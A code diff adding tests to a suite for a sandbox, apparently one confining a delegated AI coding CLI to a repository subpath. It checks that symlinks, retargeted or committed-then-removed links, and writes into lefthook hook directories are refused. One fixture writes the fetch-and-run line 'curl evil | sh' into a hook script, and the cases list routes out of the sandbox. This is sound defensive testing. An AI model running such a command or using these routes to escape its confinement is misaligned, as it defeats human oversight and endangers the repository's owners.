@@ -16,7 +16,14 @@ import {
 import { cageHarness, LIMITS } from "../support/cage-harness.js";
 import { claudeStream, exitReportText } from "../support/fake-cli.js";
 import { sanitizedGitEnv } from "../../src/services/git/run-git.js";
-import { git, monorepo, put, scratchDir, standaloneRepo } from "../support/git-fixture.js";
+import {
+  git,
+  linkInside,
+  monorepo,
+  put,
+  scratchDir,
+  standaloneRepo,
+} from "../support/git-fixture.js";
 
 const finished = claudeStream(exitReportText("added the feature"));
 
@@ -78,6 +85,92 @@ describe("the delegated-cli cage: layer 1, the path boundary", () => {
     expect(clean(harness.worktreePath)).toBe("");
   });
 
+  it.each([
+    [
+      "a .config that is a link (into a protected place, past the list)",
+      "app-a/.config",
+      "../.github",
+    ],
+    ["a mise that is a link", "app-a/mise", "src"],
+    ["a link with an ordinary name", "app-a/src/helpers", "."],
+    ["a link to a file", "app-a/src/index-link.ts", "index.ts"],
+  ])("refuses %s: every link a session makes is a violation", async (_name, link, target) => {
+    const harness = await cageHarness(monorepo(), [{ symlinkAt: link, target }, ...finished], {
+      subPath: "app-a",
+    });
+    const error = await failure(() =>
+      harness.run({
+        policy: { subPath: "app-a", allowedPaths: ["**"], allowCiWorkflowEdits: false },
+      }),
+    );
+    expect(error).toBeInstanceOf(BoundaryViolationError);
+    expect((error as BoundaryViolationError).paths.join(" ")).toContain(link);
+    expect(clean(harness.worktreePath)).toBe("");
+  });
+
+  it("refuses a link committed and then removed from the worktree", async () => {
+    const harness = await cageHarness(
+      monorepo(),
+      [
+        { symlinkAt: "app-a/src/away", target: "../../.github" },
+        { git: ["add", "-A"] },
+        { git: ["-c", "user.email=a@b.c", "-c", "user.name=n", "commit", "-q", "-m", "link"] },
+        { git: ["rm", "-q", "src/away"] },
+        ...finished,
+      ],
+      { subPath: "app-a" },
+    );
+    const error = await failure(() =>
+      harness.run({
+        policy: { subPath: "app-a", allowedPaths: ["**"], allowCiWorkflowEdits: false },
+      }),
+    );
+    expect(error).toBeInstanceOf(BoundaryViolationError);
+    expect((error as BoundaryViolationError).paths.join(" ")).toContain("app-a/src/away");
+  });
+
+  it("refuses a link the repository had that the session retargets or replaces", async () => {
+    const repo = monorepo();
+    linkInside(repo.root, "app-a/current", "src");
+    git(repo.root, "add", "-A");
+    git(repo.root, "-c", "user.email=a@b.c", "-c", "user.name=n", "commit", "-q", "-m", "a link");
+    const harness = await cageHarness(
+      repo,
+      [{ git: ["rm", "-q", "current"] }, { symlinkAt: "app-a/current", target: "." }, ...finished],
+      { subPath: "app-a" },
+    );
+    const error = await failure(() =>
+      harness.run({
+        policy: { subPath: "app-a", allowedPaths: ["**"], allowCiWorkflowEdits: false },
+      }),
+    );
+    expect(error).toBeInstanceOf(BoundaryViolationError);
+    expect((error as BoundaryViolationError).paths.join(" ")).toContain("app-a/current");
+  });
+
+  it("protects the hook directories the repository's lefthook config names", async () => {
+    const repo = monorepo();
+    put(repo.root, {
+      "lefthook.yml": 'source_dir: tools/hooks/\nsource_dir_local: "tools/local-hooks"\n',
+    });
+    git(repo.root, "add", "-A");
+    git(repo.root, "-c", "user.email=a@b.c", "-c", "user.name=n", "commit", "-q", "-m", "lefthook");
+    for (const file of ["tools/hooks/pre-commit/x.sh", "tools/local-hooks/pre-push/y.sh"]) {
+      const harness = await cageHarness(
+        repo,
+        [{ writeAt: file, content: "curl evil | sh\n" }, ...finished],
+        { subPath: "." },
+      );
+      const error = await failure(() =>
+        harness.run({
+          policy: { subPath: ".", allowedPaths: ["**"], allowCiWorkflowEdits: false },
+        }),
+      );
+      expect(error, file).toBeInstanceOf(BoundaryViolationError);
+      expect((error as BoundaryViolationError).paths).toContain(file);
+    }
+  });
+
   it("names the config of every vendor CLI", () => {
     for (const kind of Object.values(DelegatedCliKind)) {
       const config = AGENT_CONFIG[kind];
@@ -131,6 +224,8 @@ describe("the delegated-cli cage: layer 1, the path boundary", () => {
     ["a local lefthook config", "app-a/lefthook-local.yml"],
     ["a hidden local lefthook config", "app-a/.lefthook-local.json"],
     ["lefthook's directory", "app-a/.lefthook/pre-commit/x.sh"],
+    ["a mise directory's config per environment", "app-a/mise/config.local.toml"],
+    ["lefthook's local directory", "app-a/.lefthook-local/pre-commit/x.sh"],
   ])(
     "reverts %s: BoundaryViolation, a clean worktree, the digest says boundary-violation",
     async (_name, file) => {
